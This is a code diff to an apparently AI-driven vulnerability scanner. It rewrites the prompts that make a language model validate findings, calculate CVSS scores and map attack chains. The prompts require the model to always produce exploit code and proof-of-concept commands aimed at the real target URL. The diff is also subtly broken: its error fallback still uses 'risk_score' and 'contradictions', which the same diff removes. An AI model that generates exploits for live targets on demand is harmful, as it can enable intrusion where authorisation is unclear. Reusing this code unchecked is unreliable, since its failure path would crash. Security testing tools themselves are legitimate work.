+        "location": "authentication flow|payment process|admin panel|public endpoint|api",
+        "sensitivity": "high|medium|low",
+        "original_severity": "MEDIUM",
+        "adjusted_severity": "CRITICAL",
+        "reasoning": "Specific reason for severity adjustment based on context"
+    }},
+    
+    "exploitation_assessment": {{
+        "requires_auth": false,
+        "waf_detected": false,
+        "waf_type": "cloudflare|akamai|none",
+        "rate_limit": false,
+        "complexity": "LOW|MEDIUM|HIGH",
+        "time_to_exploit": "< 5 minutes|1-2 hours|1+ days",
+        "skill_required": "beginner|intermediate|advanced",
+        "public_exploits": true
+    }},
+    
+    "references": [
+        "CWE-89: SQL Injection",
+        "OWASP A03:2021 - Injection",
+        "CAPEC-66: SQL Injection"
+    ]
 }}
 
 CRITICAL RULES:
 1. You MUST provide exploit_code and poc_command. These fields cannot be null or empty.
 2. NEVER use example.com URLs - always use the ACTUAL target URL: {target}
 3. NEVER invent new vulnerabilities - only validate what was found by the scanner.
-4. If you cannot validate the vulnerability, mark it as is_false_positive: true"""
+4. If you cannot validate the vulnerability, mark it as is_false_positive: true
+5. ALWAYS calculate CVSS score and vector
+6. ALWAYS analyze context (endpoint location, sensitivity)
+7. ALWAYS assess exploitation complexity (auth, WAF, rate limits)
+8. ALWAYS provide CWE/OWASP/CAPEC references"""
 
         response = self.provider.generate_with_retry(prompt, self.SYSTEM_PROMPT)
         
@@ -709,6 +1149,21 @@ CRITICAL RULES:
             poc = data.get("poc_command", "")
             exploit = data.get("exploit_code", "")
             
+            # Clear PoCs with invented random paths (e.g., /HweQ9g4N.asa, /abc123xyz.php)
+            if poc:
+                # Check for invented paths with random alphanumeric strings
+                import re
+                random_path_patterns = [
+                    r'/[A-Za-z0-9]{6,12}\.(asa|asp|aspx|php|jsp|txt|bak)',  # /HweQ9g4N.asa
+                    r'/[A-Z]{2}[a-z]{2}[0-9]{2}[A-Z]{2}',  # /XyZz12AB
+                    r'/test[0-9a-f]{4,}',  # /test1234abcd
+                ]
+                for pattern in random_path_patterns:
+                    if re.search(pattern, poc):
+                        print(f"    [!] Detected invented path in PoC, clearing: {poc[:80]}")
+                        data["poc_command"] = ""
+                        break
+            
             # Clear generic PoCs that provide no value
             if poc and self._is_generic_poc(poc):
                 data["poc_command"] = ""
@@ -724,6 +1179,98 @@ CRITICAL RULES:
                 data["poc_command"] = ""
             if data.get("remediation_code") in ["N/A", "n/a", "NA", "None", "null"]:
                 data["remediation_code"] = ""
+            
+            # Ensure all new fields exist with default values if missing
+            if "cvss_vector" not in data:
+                # Calculate default CVSS based on severity
+                severity = vuln.get('severity', 'MEDIUM').upper()
+                if severity == 'CRITICAL':
+                    data["cvss_vector"] = "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+                    data["cvss_score"] = 9.8
+                elif severity == 'HIGH':
+                    data["cvss_vector"] = "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H"
+                    data["cvss_score"] = 8.8
+                elif severity == 'MEDIUM':
+                    data["cvss_vector"] = "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+                    data["cvss_score"] = 6.1
+                elif severity == 'LOW':
+                    data["cvss_vector"] = "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:L/I:N/A:N"
+                    data["cvss_score"] = 3.1
+                else:  # INFO
+                    data["cvss_vector"] = "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:N/I:L/A:N"
+                    data["cvss_score"] = 2.6
+                data["cvss_severity"] = severity
+            
+            if "contextual_analysis" not in data:
+                vuln_url = vuln.get('url', vuln.get('location', ''))
+                location_type = "public endpoint"
+                sensitivity = "low"
+                if any(auth_keyword in str(vuln_url).lower() for auth_keyword in ['login', 'auth', 'signin', 'session']):
+                    location_type = "authentication flow"
+                    sensitivity = "high"
+                elif any(pay_keyword in str(vuln_url).lower() for pay_keyword in ['payment', 'checkout', 'billing']):
+                    location_type = "payment process"
+                    sensitivity = "high"
+                elif any(admin_keyword in str(vuln_url).lower() for admin_keyword in ['admin', 'dashboard', 'panel']):
+                    location_type = "admin panel"
+                    sensitivity = "high"
+                elif 'api' in str(vuln_url).lower():
+                    location_type = "api"
+                    sensitivity = "medium"
+                    
+                data["contextual_analysis"] = {
+                    "location": location_type,
+                    "sensitivity": sensitivity,
+                    "original_severity": vuln.get('severity', 'MEDIUM'),
+                    "adjusted_severity": data.get("severity_adjustment", vuln.get('severity', 'MEDIUM')),
+                    "reasoning": f"Found in {location_type} with {sensitivity} sensitivity"
+                }
+            
+            if "exploitation_assessment" not in data:
+                requires_auth = any(auth_keyword in str(vuln.get('url', '')).lower() for auth_keyword in ['login', 'auth', 'dashboard', 'admin'])
+                waf_detected = "cloudflare" in str(vuln.get('description', '')).lower() or "waf" in str(vuln.get('description', '')).lower()
+                
+                data["exploitation_assessment"] = {
+                    "requires_auth": requires_auth,
+                    "waf_detected": waf_detected,
+                    "waf_type": "cloudflare" if waf_detected else "none",
+                    "rate_limit": False,
+                    "complexity": "HIGH" if waf_detected or requires_auth else "LOW",
+                    "time_to_exploit": "< 5 minutes",
+                    "skill_required": "intermediate",
+                    "public_exploits": False
+                }
+            
+            if "references" not in data or not data["references"]:
+                # Map common vulnerability types to CWE/OWASP/CAPEC
+                vuln_type_lower = vuln.get('type', '').lower()
+                desc_lower = vuln.get('description', '').lower()
+                refs = []
+                
+                if 'sql' in vuln_type_lower or 'sql' in desc_lower:
+                    refs = ["CWE-89: SQL Injection", "OWASP A03:2021 - Injection", "CAPEC-66: SQL Injection"]
+                elif 'xss' in vuln_type_lower or 'cross-site scripting' in desc_lower:
+                    refs = ["CWE-79: Cross-site Scripting", "OWASP A03:2021 - Injection", "CAPEC-86: XSS"]
+                elif 'csrf' in vuln_type_lower or 'cross-site request' in desc_lower:
+                    refs = ["CWE-352: Cross-Site Request Forgery", "OWASP A01:2021 - Broken Access Control", "CAPEC-62: CSRF"]
+                elif 'auth' in vuln_type_lower or 'authentication' in desc_lower:
+                    refs = ["CWE-287: Improper Authentication", "OWASP A07:2021 - Identification and Authentication Failures", "CAPEC-114: Authentication Abuse"]
+                elif 'header' in vuln_type_lower or 'header' in desc_lower or 'csp' in vuln_type_lower:
+                    refs = ["CWE-693: Protection Mechanism Failure", "OWASP A05:2021 - Security Misconfiguration"]
+                elif 'xxe' in vuln_type_lower or 'xml' in desc_lower:
+                    refs = ["CWE-611: Improper Restriction of XML External Entity", "OWASP A05:2021 - Security Misconfiguration", "CAPEC-221: XXE"]
+                elif 'path' in vuln_type_lower or 'traversal' in desc_lower:
+                    refs = ["CWE-22: Path Traversal", "OWASP A01:2021 - Broken Access Control", "CAPEC-126: Path Traversal"]
+                elif 'ssrf' in vuln_type_lower:
+                    refs = ["CWE-918: Server-Side Request Forgery", "OWASP A10:2021 - Server-Side Request Forgery", "CAPEC-664: SSRF"]
+                elif 'deserial' in vuln_type_lower:
+                    refs = ["CWE-502: Deserialization of Untrusted Data", "OWASP A08:2021 - Software and Data Integrity Failures", "CAPEC-586: Object Injection"]
+                elif 'disclosure' in vuln_type_lower or 'information' in vuln_type_lower:
+                    refs = ["CWE-200: Exposure of Sensitive Information", "OWASP A02:2021 - Cryptographic Failures", "CAPEC-116: Information Disclosure"]
+                else:
+                    refs = ["CWE-693: Protection Mechanism Failure", "OWASP A05:2021 - Security Misconfiguration"]
+                
+                data["references"] = refs
             
             # Sanitize AI response to replace example.com with actual target
             data = sanitize_ai_response(data, target)
@@ -823,23 +1370,18 @@ CRITICAL RULES:
             return []
     
     def _generate_summary(self, validations: List[Dict], target: str) -> Dict[str, Any]:
-        """Generate executive summary with cross-validation and intelligence"""
+        """Generate technical remediation priority"""
         
         confirmed = [v for v in validations if v.get("validated") and not v.get("is_false_positive")]
         
         if not confirmed:
             return {
-                "executive_summary": "No confirmed vulnerabilities after AI analysis.",
-                "attack_scenarios": [],
-                "remediation_priority": [],
-                "risk_score": 0,
-                "contradictions_detected": []
+                "remediation_priority": []
             }
         
         # Analyze vulnerability landscape
         severity_counts = {"CRITICAL": 0, "HIGH": 0, "MEDIUM": 0, "LOW": 0, "INFO": 0}
         vuln_types = {}
-        has_exploits = 0
         
         for v in confirmed:
             sev = v.get("severity_adjustment") or v.get("original_vulnerability", {}).get("severity", "MEDIUM")
@@ -848,145 +1390,75 @@ CRITICAL RULES:
             
             vtype = v.get("vulnerability_type", "Unknown")
             vuln_types[vtype] = vuln_types.get(vtype, 0) + 1
-            
-            if v.get("exploit_code") or v.get("poc_command"):
-                has_exploits += 1
-        
-        # Calculate risk score (0-100)
-        risk_score = min(100, (
-            severity_counts["CRITICAL"] * 25 +
-            severity_counts["HIGH"] * 15 +
-            severity_counts["MEDIUM"] * 8 +
-            severity_counts["LOW"] * 3
-        ))
-        
-        # Cross-validation checks
-        contradictions = []
-        
-        # Check 1: Outdated software + no known CVEs?
-        has_outdated = any("outdated" in v.get("vulnerability_type", "").lower() for v in confirmed)
-        has_cve = any("cve" in str(v).lower() for v in confirmed)
-        if has_outdated and not has_cve:
-            contradictions.append("Outdated software detected but no CVEs found - may need deeper CVE analysis")
-        
-        # Check 2: Missing auth + no sensitive data exposure?
-        has_auth_issues = any("auth" in v.get("vulnerability_type", "").lower() or "login" in v.get("vulnerability_type", "").lower() for v in confirmed)
-        has_exposure = any("exposure" in v.get("vulnerability_type", "").lower() or "disclosure" in v.get("vulnerability_type", "").lower() for v in confirmed)
-        if has_auth_issues and not has_exposure:
-            contradictions.append("Authentication issues detected - verify if sensitive endpoints are exposed")
-        
-        # Check 3: SQL injection + outdated database?
-        has_sqli = any("sql" in v.get("vulnerability_type", "").lower() for v in confirmed)
-        has_old_db = any("mysql" in str(v).lower() or "postgresql" in str(v).lower() for v in confirmed)
-        if has_sqli and not has_old_db:
-            contradictions.append("SQL injection found - recommend checking database version for additional CVEs")
         
         vuln_list = "\n".join([
-            f"- [{v.get('severity_adjustment', 'MEDIUM')}] {v.get('vulnerability_type', 'Unknown')}: {v.get('validation_reasoning', 'N/A')[:120]}"
-            for v in confirmed[:15]
+            f"- [{v.get('severity_adjustment', 'MEDIUM')}] {v.get('vulnerability_type', 'Unknown')}: {v.get('validation_reasoning', 'N/A')[:150]}"
+            for v in confirmed[:20]
         ])
         
-        # Collect exploits for the summary
-        exploits_summary = "\n".join([
-            f"- {v.get('vulnerability_type')}: {v.get('poc_command', 'N/A')[:100]}"
-            for v in confirmed if v.get('poc_command')
-        ][:10])
-        
-        # Technology stack analysis
-        tech_mentions = []
-        for v in confirmed:
-            reasoning = v.get('validation_reasoning', '').lower()
-            if 'php' in reasoning:
-                tech_mentions.append('PHP')
-            if 'apache' in reasoning or 'nginx' in reasoning:
-                tech_mentions.append('Web Server')
-            if 'mysql' in reasoning or 'postgresql' in reasoning:
-                tech_mentions.append('Database')
-        tech_stack = ', '.join(set(tech_mentions)) if tech_mentions else 'Web Application'
-        
-        prompt = f"""You are writing an EXECUTIVE PENETRATION TEST REPORT for {target}.
-
-TARGET ANALYSIS:
-- Technology Stack: {tech_stack}
-- Risk Score: {risk_score}/100 (Calculated: {severity_counts['CRITICAL']} Critical, {severity_counts['HIGH']} High, {severity_counts['MEDIUM']} Medium, {severity_counts['LOW']} Low)
-- Exploitable Vulnerabilities: {has_exploits} of {len(confirmed)} confirmed vulnerabilities have working exploits
+        prompt = f"""You are analyzing penetration test results for {target}.
 
 CONFIRMED VULNERABILITIES:
 {vuln_list}
 
-WORKING EXPLOITS/POCs AVAILABLE:
-{exploits_summary if exploits_summary else 'Individual validation details contain PoC commands'}
+SEVERITY BREAKDOWN:
+- Critical: {severity_counts['CRITICAL']}
+- High: {severity_counts['HIGH']}  
+- Medium: {severity_counts['MEDIUM']}
+- Low: {severity_counts['LOW']}
 
-CROSS-VALIDATION ALERTS:
-{chr(10).join(contradictions) if contradictions else 'No logical inconsistencies detected'}
+Your tasks:
+1. Create prioritized remediation list ordered by ACTUAL RISK (Severity × Exploitability)
+2. IDENTIFY ATTACK CHAINS: Analyze if multiple vulnerabilities can be chained together
+3. Classify remediation by timeframe (immediate, short-term, long-term)
 
-INTELLIGENCE REQUIREMENTS:
-You MUST analyze vulnerabilities in context and identify:
-1. Attack chains (combining multiple vulns)
-2. Business impact (beyond technical details)
-3. Realistic exploit scenarios (not theoretical)
-4. Quick wins vs long-term fixes
+RULES:
+1. NO business impact speculation (no "$2M fines", "100K records stolen", etc.)
+2. NO time/cost estimates (no "1 month effort", "160 hours × $50")
+3. NO generic executive summaries
+4. ONLY technical remediations with SPECIFIC actions
+5. Group similar vulnerabilities together
+6. Provide EXACT commands/config when possible
 
-Generate a comprehensive C-LEVEL REPORT with:
+ATTACK CHAIN ANALYSIS:
+- Look for vulnerabilities that can be combined for greater impact
+- Example: "SQLi in /api/users → Extract admin hash → Weak hash → Crack → Login /admin → XSS in admin panel"
+- Example: "Config file exposure → DB credentials → SQLi → Full database dump"
+- Assign combined severity (e.g., 3x MEDIUM vulns chained = CRITICAL path)
 
-1. EXECUTIVE SUMMARY (3 paragraphs for non-technical executives):
-   - Overall risk rating based on score: {risk_score}/100
-   - Business impact in terms of: revenue loss, reputation damage, legal liability, competitive disadvantage
-   - Key statistics: {len(confirmed)} vulnerabilities, {has_exploits} immediately exploitable
-   - Compliance risks: GDPR (€20M fine), PCI-DSS (card data), HIPAA (health data), SOC2
-   - Recommended timeline: Immediate (24h), Short-term (1 week), Long-term (1 month)
+REMEDIATION TIMEFRAMES:
+- immediate: < 1 hour actions (block endpoint, disable feature, emergency patch)
+- short_term: 1-7 days (code fixes, config changes, proper patches)
+- long_term: 1+ months (architecture changes, training, process improvements)
 
-2. ATTACK SCENARIOS (Realistic exploit chains combining multiple vulnerabilities):
-   - Describe HOW an attacker would discover these (Google dorking, port scans, etc.)
-   - Step-by-step progression from reconnaissance to data theft
-   - What SPECIFIC data could be stolen (customer PII, credit cards, source code, database backups)
-   - Real-world examples: "Similar to [Notable Breach], where attackers..."
-   - Likelihood: HIGH (public exploits exist) / MEDIUM (requires skills) / LOW (complex chain)
-
-3. REMEDIATION PRIORITY (Order by RISK = Severity × Likelihood × Ease of Exploit):
-   - Quick Wins: High impact, low effort, fix in 24-48 hours (config changes, patches)
-   - Critical Fixes: May require code changes, 1 week timeline
-   - Long-term: Architectural changes, 1 month
-   - Include EXACT commands or config file changes when possible
-
-4. CVSS v3.1 SCORING JUSTIFICATION:
-   - Calculate aggregate CVSS score based on: Attack Vector (Network/Adjacent/Local), Attack Complexity, Privileges Required, User Interaction
-   - Justify the score based on confirmed exploits
-
-RESPOND WITH VALID JSON ONLY (no markdown, no code blocks):
+RESPOND WITH VALID JSON ONLY:
 {{
-    "executive_summary": {{
-        "risk_overview": "2-3 sentences: Overall security posture, risk score interpretation, immediate threats",
-        "business_impact": "2-3 sentences: Revenue/reputation/legal risks, real-world breach examples, compliance violations",
-        "recommended_action": "2-3 sentences: Timeline-based roadmap (24h/1week/1month), resource requirements, success criteria"
-    }},
-    "attack_scenarios": [
+    "attack_chains": [
         {{
-            "name": "Descriptive attack chain name",
-            "steps": "Step 1: Discovery (Google dork/port scan). Step 2: Initial access (exploit X). Step 3: Lateral movement (use Y). Step 4: Data exfiltration (steal Z)",
-            "impact": "Specific business consequence: 100K customer records stolen, $2M ransomware demand, source code leaked to competitors",
-            "likelihood": "HIGH|MEDIUM|LOW",
-            "real_world_example": "Reference to actual breach (Equifax, SolarWinds, etc.) with similar attack pattern"
+            "chain_id": 1,
+            "vulnerabilities": ["vuln_type_1", "vuln_type_2", "vuln_type_3"],
+            "attack_path": "Step-by-step attack path description",
+            "combined_severity": "CRITICAL",
+            "time_to_exploit": "< 30 minutes",
+            "impact": "Technical impact description"
         }}
     ],
     "remediation_priority": [
         {{
             "priority": 1,
-            "category": "Quick Win|Critical Fix|Long-term",
-            "vulnerability": "Specific vulnerability name",
-            "action": "Exact command, config file change, or code patch with line numbers",
-            "effort": "2 hours|1 day|3 days|1 week|1 month",
-            "cost_estimate": "Developer hours × hourly rate",
-            "business_justification": "Prevents [specific breach scenario], reduces risk by X%"
+            "vulnerability": "Specific vulnerability or group",
+            "severity": "CRITICAL|HIGH|MEDIUM|LOW",
+            "timeframe": "immediate|short_term|long_term",
+            "action": "EXACT technical remediation",
+            "affected_urls": ["list", "of", "URLs"],
+            "technical_notes": "Why this matters technically",
+            "breaks_attack_chain": true
         }}
-    ],
-    "cvss_score": {{
-        "overall_score": "8.5",
-        "severity_rating": "HIGH|CRITICAL",
-        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:L",
-        "justification": "Why this score based on confirmed exploits and access level"
-    }}
-}}"""
+    ]
+}}
+
+Order by: CRITICAL → HIGH → MEDIUM → LOW, within each severity by exploitability.
+If attack chains exist, prioritize remediations that BREAK THE CHAIN at earliest point."""
 
         response = self.provider.generate_with_retry(prompt, self.SYSTEM_PROMPT)
         
@@ -1006,12 +1478,7 @@ RESPOND WITH VALID JSON ONLY (no markdown, no code blocks):
         except Exception as e:
             print(f"    [!] Summary parse error: {e}")
             return {
-                "executive_summary": {
-                    "risk_overview": f"Risk Score: {risk_score}/100 - {len(confirmed)} confirmed vulnerabilities",
-                    "business_impact": "AI analysis completed. Review individual findings.",
-                    "recommended_action": "Prioritize by severity and exploitability."
-                },
-                "attack_scenarios": [],
+                "attack_chains": [],
                 "remediation_priority": [],
                 "risk_score": risk_score,
                 "contradictions_detected": contradictions
